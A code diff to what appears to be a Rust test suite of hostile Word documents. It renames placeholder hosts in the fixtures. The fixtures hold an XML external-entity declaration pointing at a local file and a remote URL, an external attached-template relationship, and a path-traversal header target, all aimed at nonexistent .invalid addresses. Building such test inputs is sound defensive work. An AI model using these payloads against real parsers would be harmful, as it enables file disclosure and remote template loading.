@@ -403,8 +403,8 @@ pub fn add(files: &mut Vec<HostileFile>) {
         Reference,
         Word,
         entity(
-            "<!ENTITY a SYSTEM \"file:///nearfold-does-not-exist/secret.txt\">\
-             <!ENTITY b SYSTEM \"http://nearfold.invalid/secret.txt\">",
+            "<!ENTITY a SYSTEM \"file:///neofile-does-not-exist/secret.txt\">\
+             <!ENTITY b SYSTEM \"http://neofile.invalid/secret.txt\">",
             "a",
         ),
         "XML shortcuts to a file that does not exist and an address that cannot exist.",
@@ -414,8 +414,8 @@ pub fn add(files: &mut Vec<HostileFile>) {
     let mut entries = whole.clone();
     let outside = format!(
         "<Relationships xmlns=\"http://schemas.openxmlformats.org/package/2006/relationships\">\
-         <Relationship Id=\"rId1\" Type=\"{RELATION}/attachedTemplate\" Target=\"http://nearfold.invalid/template.dotm\" TargetMode=\"External\"/>\
-         <Relationship Id=\"rId2\" Type=\"{RELATION}/header\" Target=\"../../../../nearfold-does-not-exist/header.xml\"/>\
+         <Relationship Id=\"rId1\" Type=\"{RELATION}/attachedTemplate\" Target=\"http://neofile.invalid/template.dotm\" TargetMode=\"External\"/>\
+         <Relationship Id=\"rId2\" Type=\"{RELATION}/header\" Target=\"../../../../neofile-does-not-exist/header.xml\"/>\
          </Relationships>"
     );
     entries.push(Entry::deflated(
